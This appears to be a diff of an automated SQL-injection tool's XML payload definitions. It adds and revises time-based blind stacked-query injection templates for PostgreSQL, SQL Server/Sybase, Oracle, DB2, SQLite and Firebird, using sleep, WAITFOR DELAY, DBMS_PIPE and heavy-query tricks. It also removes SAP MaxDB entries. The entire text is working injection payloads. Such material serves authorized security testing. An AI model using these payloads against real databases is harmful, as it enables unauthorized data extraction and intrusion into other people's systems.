@@ -130,7 +130,7 @@
         <risk>1</risk>
         <clause>1-8</clause>
         <where>1</where>
-        <vector>;SELECT (CASE WHEN ([INFERENCE]) THEN (SELECT [RANDNUM] FROM PG_SLEEP([SLEEPTIME])) ELSE [RANDNUM] END)</vector>
+        <vector>;SELECT [RANDNUM] FROM PG_SLEEP(CASE WHEN ([INFERENCE]) THEN [SLEEPTIME] ELSE 0 END)</vector>
         <request>
             <payload>;SELECT PG_SLEEP([SLEEPTIME])</payload>
             <comment>--</comment>
@@ -151,7 +151,7 @@
         <risk>1</risk>
         <clause>1-8</clause>
         <where>1</where>
-        <vector>;SELECT (CASE WHEN ([INFERENCE]) THEN (SELECT [RANDNUM] FROM PG_SLEEP([SLEEPTIME])) ELSE [RANDNUM] END)</vector>
+        <vector>;SELECT [RANDNUM] FROM PG_SLEEP(CASE WHEN ([INFERENCE]) THEN [SLEEPTIME] ELSE 0 END)</vector>
         <request>
             <payload>;SELECT PG_SLEEP([SLEEPTIME])</payload>
         </request>
@@ -207,7 +207,7 @@
         <title>PostgreSQL &lt; 8.2 stacked queries (Glibc - comment)</title>
         <stype>4</stype>
         <level>3</level>
-        <risk>1</risk>
+        <risk>3</risk>
         <clause>1-8</clause>
         <where>1</where>
         <vector>;SELECT (CASE WHEN ([INFERENCE]) THEN (SELECT [RANDNUM] FROM SLEEP([SLEEPTIME])) ELSE [RANDNUM] END)</vector>
@@ -229,7 +229,7 @@
         <title>PostgreSQL &lt; 8.2 stacked queries (Glibc)</title>
         <stype>4</stype>
         <level>5</level>
-        <risk>1</risk>
+        <risk>3</risk>
         <clause>1-8</clause>
         <where>1</where>
         <vector>;SELECT (CASE WHEN ([INFERENCE]) THEN (SELECT [RANDNUM] FROM SLEEP([SLEEPTIME])) ELSE [RANDNUM] END)</vector>
@@ -329,15 +329,57 @@
     </test>
 
     <test>
+        <title>Microsoft SQL Server/Sybase stacked queries (no semicolon)</title>
+        <stype>4</stype>
+        <level>5</level>
+        <risk>1</risk>
+        <clause>1-8</clause>
+        <where>1</where>
+        <vector> IF([INFERENCE]) WAITFOR DELAY '0:0:[SLEEPTIME]'</vector>
+        <request>
+            <payload> WAITFOR DELAY '0:0:[SLEEPTIME]'</payload>
+            <comment>--</comment>
+        </request>
+        <response>
+            <time>[SLEEPTIME]</time>
+        </response>
+        <details>
+            <dbms>Microsoft SQL Server</dbms>
+            <dbms>Sybase</dbms>
+        </details>
+    </test>
+
+    <test>
+        <title>Microsoft SQL Server/Sybase stacked queries (DECLARE - no semicolon)</title>
+        <stype>4</stype>
+        <level>5</level>
+        <risk>1</risk>
+        <clause>1-8</clause>
+        <where>1</where>
+        <vector> DECLARE @x CHAR(9) SET @x=0x303a303a3[SLEEPTIME] IF([INFERENCE]) WAITFOR DELAY @x</vector>
+        <request>
+            <payload> DECLARE @x CHAR(9) SET @x=0x303a303a3[SLEEPTIME] WAITFOR DELAY @x</payload>
+            <comment>--</comment>
+        </request>
+        <response>
+            <time>[SLEEPTIME]</time>
+        </response>
+        <details>
+            <dbms>Microsoft SQL Server</dbms>
+            <dbms>Sybase</dbms>
+        </details>
+    </test>
+
+    <test>
         <title>Oracle stacked queries (DBMS_PIPE.RECEIVE_MESSAGE - comment)</title>
         <stype>4</stype>
         <level>1</level>
         <risk>1</risk>
         <clause>1-8</clause>
         <where>1</where>
-        <vector>;SELECT CASE WHEN ([INFERENCE]) THEN DBMS_PIPE.RECEIVE_MESSAGE('[RANDSTR]',[SLEEPTIME]) ELSE [RANDNUM] END FROM DUAL</vector>
+        <vector>;SELECT CASE WHEN ([INFERENCE]) THEN SYS.DBMS_PIPE.RECEIVE_MESSAGE('[RANDSTR]',[SLEEPTIME]) ELSE [RANDNUM] END FROM DUAL</vector>
         <request>
-            <payload>;SELECT DBMS_PIPE.RECEIVE_MESSAGE('[RANDSTR]',[SLEEPTIME]) FROM DUAL</payload>
+            <payload>;SELECT SYS.DBMS_PIPE.RECEIVE_MESSAGE('[RANDSTR]',[SLEEPTIME]) FROM DUAL</payload>
             <comment>--</comment>
         </request>
         <response>
@@ -355,9 +397,9 @@
         <risk>1</risk>
         <clause>1-8</clause>
         <where>1</where>
-        <vector>;SELECT CASE WHEN ([INFERENCE]) THEN DBMS_PIPE.RECEIVE_MESSAGE('[RANDSTR]',[SLEEPTIME]) ELSE [RANDNUM] END FROM DUAL</vector>
+        <vector>;SELECT CASE WHEN ([INFERENCE]) THEN SYS.DBMS_PIPE.RECEIVE_MESSAGE('[RANDSTR]',[SLEEPTIME]) ELSE [RANDNUM] END FROM DUAL</vector>
         <request>
-            <payload>;SELECT DBMS_PIPE.RECEIVE_MESSAGE('[RANDSTR]',[SLEEPTIME]) FROM DUAL</payload>
+            <payload>;SELECT SYS.DBMS_PIPE.RECEIVE_MESSAGE('[RANDSTR]',[SLEEPTIME]) FROM DUAL</payload>
         </request>
         <response>
             <time>[SLEEPTIME]</time>
@@ -485,6 +527,45 @@
     </test>
 
     <test>
+        <title>IBM DB2 stacked queries (DBMS_PIPE.RECEIVE_MESSAGE - comment)</title>
+        <stype>4</stype>
+        <level>2</level>
+        <risk>1</risk>
+        <clause>1-8</clause>
+        <where>1</where>
+        <vector>;SELECT CASE WHEN ([INFERENCE]) THEN SYSIBMADM.DBMS_PIPE.RECEIVE_MESSAGE('[RANDSTR]',[SLEEPTIME]) ELSE [RANDNUM] END FROM SYSIBM.SYSDUMMY1</vector>
+        <request>
+            <payload>;SELECT SYSIBMADM.DBMS_PIPE.RECEIVE_MESSAGE('[RANDSTR]',[SLEEPTIME]) FROM SYSIBM.SYSDUMMY1</payload>
+            <comment>--</comment>
+        </request>
+        <response>
+            <time>[SLEEPTIME]</time>
+        </response>
+        <details>
+            <dbms>IBM DB2</dbms>
+        </details>
+    </test>
+
+    <test>
+        <title>IBM DB2 stacked queries (DBMS_PIPE.RECEIVE_MESSAGE)</title>
+        <stype>4</stype>
+        <level>4</level>
+        <risk>1</risk>
+        <clause>1-8</clause>
+        <where>1</where>
+        <vector>;SELECT CASE WHEN ([INFERENCE]) THEN SYSIBMADM.DBMS_PIPE.RECEIVE_MESSAGE('[RANDSTR]',[SLEEPTIME]) ELSE [RANDNUM] END FROM SYSIBM.SYSDUMMY1</vector>
+        <request>
+            <payload>;SELECT SYSIBMADM.DBMS_PIPE.RECEIVE_MESSAGE('[RANDSTR]',[SLEEPTIME]) FROM SYSIBM.SYSDUMMY1</payload>
+        </request>
+        <response>
+            <time>[SLEEPTIME]</time>
+        </response>
+        <details>
+            <dbms>IBM DB2</dbms>
+        </details>
+    </test>
+
+    <test>
         <title>IBM DB2 stacked queries (heavy query - comment)</title>
         <stype>4</stype>
         <level>3</level>
@@ -524,15 +605,15 @@
     </test>
 
     <test>
-        <title>SQLite &gt; 2.0 stacked queries (heavy query - comment)</title>
+        <title>SQLite &gt;= 3.8.3 stacked queries (heavy query - comment)</title>
         <stype>4</stype>
         <level>3</level>
         <risk>2</risk>
         <clause>1-8</clause>
         <where>1</where>
-        <vector>;SELECT (CASE WHEN ([INFERENCE]) THEN (LIKE('ABCDEFG',UPPER(HEX(RANDOMBLOB([SLEEPTIME]00000000/2))))) ELSE [RANDNUM] END)</vector>
+        <vector>;SELECT (CASE WHEN ([INFERENCE]) THEN (WITH r(i) AS (SELECT 1 UNION ALL SELECT 1 FROM r LIMIT [SLEEPTIME]0000000) SELECT COUNT(*) FROM r) ELSE [RANDNUM] END)</vector>
         <request>
-            <payload>;SELECT LIKE('ABCDEFG',UPPER(HEX(RANDOMBLOB([SLEEPTIME]00000000/2))))</payload>
+            <payload>;SELECT (WITH r(i) AS (SELECT 1 UNION ALL SELECT 1 FROM r LIMIT [SLEEPTIME]0000000) SELECT COUNT(*) FROM r)</payload>
             <comment>--</comment>
         </request>
         <response>
@@ -540,27 +621,27 @@
         </response>
         <details>
             <dbms>SQLite</dbms>
-            <dbms_version>&gt; 2.0</dbms_version>
+            <dbms_version>&gt;= 3.8.3</dbms_version>
         </details>
     </test>
 
     <test>
-        <title>SQLite &gt; 2.0 stacked queries (heavy query)</title>
+        <title>SQLite &gt;= 3.8.3 stacked queries (heavy query)</title>
         <stype>4</stype>
         <level>5</level>
         <risk>2</risk>
         <clause>1-8</clause>
         <where>1</where>
-        <vector>;SELECT (CASE WHEN ([INFERENCE]) THEN (LIKE('ABCDEFG',UPPER(HEX(RANDOMBLOB([SLEEPTIME]00000000/2))))) ELSE [RANDNUM] END)</vector>
+        <vector>;SELECT (CASE WHEN ([INFERENCE]) THEN (WITH r(i) AS (SELECT 1 UNION ALL SELECT 1 FROM r LIMIT [SLEEPTIME]0000000) SELECT COUNT(*) FROM r) ELSE [RANDNUM] END)</vector>
         <request>
-            <payload>;SELECT LIKE('ABCDEFG',UPPER(HEX(RANDOMBLOB([SLEEPTIME]00000000/2))))</payload>
+            <payload>;SELECT (WITH r(i) AS (SELECT 1 UNION ALL SELECT 1 FROM r LIMIT [SLEEPTIME]0000000) SELECT COUNT(*) FROM r)</payload>
         </request>
         <response>
             <time>[DELAYED]</time>
         </response>
         <details>
             <dbms>SQLite</dbms>
-            <dbms_version>&gt; 2.0</dbms_version>
+            <dbms_version>&gt;= 3.8.3</dbms_version>
         </details>
     </test>
 
@@ -571,9 +652,9 @@
         <risk>2</risk>
         <clause>1-8</clause>
         <where>1</where>
-        <vector>;SELECT IIF(([INFERENCE]),(SELECT COUNT(*) FROM RDB$FIELDS AS T1,RDB$TYPES AS T2,RDB$COLLATIONS AS T3,RDB$FUNCTIONS AS T4),[RANDNUM]) FROM RDB$DATABASE</vector>
+        <vector>;SELECT IIF(([INFERENCE]),(SELECT COUNT(*) FROM RDB$FIELDS AS T1,RDB$TYPES AS T2,RDB$COLLATIONS AS T3 LEFT JOIN RDB$FUNCTIONS AS T4 ON T3.RDB$SYSTEM_FLAG=1),[RANDNUM]) FROM RDB$DATABASE</vector>
         <request>
-            <payload>;SELECT COUNT(*) FROM RDB$FIELDS AS T1,RDB$TYPES AS T2,RDB$COLLATIONS AS T3,RDB$FUNCTIONS AS T4</payload>
+            <payload>;SELECT COUNT(*) FROM RDB$FIELDS AS T1,RDB$TYPES AS T2,RDB$COLLATIONS AS T3 LEFT JOIN RDB$FUNCTIONS AS T4 ON T3.RDB$SYSTEM_FLAG=1</payload>
             <comment>--</comment>
         </request>
         <response>
@@ -592,9 +673,9 @@
         <risk>2</risk>
         <clause>1-8</clause>
         <where>1</where>
-        <vector>;SELECT IIF(([INFERENCE]),(SELECT COUNT(*) FROM RDB$FIELDS AS T1,RDB$TYPES AS T2,RDB$COLLATIONS AS T3,RDB$FUNCTIONS AS T4),[RANDNUM]) FROM RDB$DATABASE</vector>
+        <vector>;SELECT IIF(([INFERENCE]),(SELECT COUNT(*) FROM RDB$FIELDS AS T1,RDB$TYPES AS T2,RDB$COLLATIONS AS T3 LEFT JOIN RDB$FUNCTIONS AS T4 ON T3.RDB$SYSTEM_FLAG=1),[RANDNUM]) FROM RDB$DATABASE</vector>
         <request>
-            <payload>;SELECT COUNT(*) FROM RDB$FIELDS AS T1,RDB$TYPES AS T2,RDB$COLLATIONS AS T3,RDB$FUNCTIONS AS T4</payload>
+            <payload>;SELECT COUNT(*) FROM RDB$FIELDS AS T1,RDB$TYPES AS T2,RDB$COLLATIONS AS T3 LEFT JOIN RDB$FUNCTIONS AS T4 ON T3.RDB$SYSTEM_FLAG=1</payload>
         </request>
         <response>
             <time>[DELAYED]</time>
@@ -602,45 +683,6 @@
         <details>
             <dbms>Firebird</dbms>
             <dbms_version>&gt;= 2.0</dbms_version>
-        </details>
-    </test>
-
-    <test>
-        <title>SAP MaxDB stacked queries (heavy query - comment)</title>
-        <stype>4</stype>
-        <level>4</level>
-        <risk>2</risk>
-        <clause>1-8</clause>
-        <where>1</where>
-        <vector>;SELECT COUNT(*) FROM (SELECT * FROM DOMAIN.DOMAINS WHERE ([INFERENCE])) AS T1,(SELECT * FROM DOMAIN.COLUMNS WHERE ([INFERENCE])) AS T2,(SELECT * FROM DOMAIN.TABLES WHERE ([INFERENCE])) AS T3</vector>
-        <request>
-            <payload>;SELECT COUNT(*) FROM DOMAIN.DOMAINS AS T1,DOMAIN.COLUMNS AS T2,DOMAIN.TABLES AS T3</payload>
-            <comment>--</comment>
-        </request>
-        <response>
-            <time>[DELAYED]</time>
-        </response>
-        <details>
-            <dbms>SAP MaxDB</dbms>
-        </details>
-    </test>
-
-    <test>
-        <title>SAP MaxDB stacked queries (heavy query)</title>
-        <stype>4</stype>
-        <level>5</level>
-        <risk>2</risk>
-        <clause>1-8</clause>
-        <where>1</where>
-        <vector>;SELECT COUNT(*) FROM (SELECT * FROM DOMAIN.DOMAINS WHERE ([INFERENCE])) AS T1,(SELECT * FROM DOMAIN.COLUMNS WHERE ([INFERENCE])) AS T2,(SELECT * FROM DOMAIN.TABLES WHERE ([INFERENCE])) AS T3</vector>
-        <request>
-            <payload>;SELECT COUNT(*) FROM DOMAIN.DOMAINS AS T1,DOMAIN.COLUMNS AS T2,DOMAIN.TABLES AS T3</payload>
-        </request>
-        <response>
-            <time>[DELAYED]</time>
-        </response>
-        <details>
-            <dbms>SAP MaxDB</dbms>
         </details>
     </test>
 
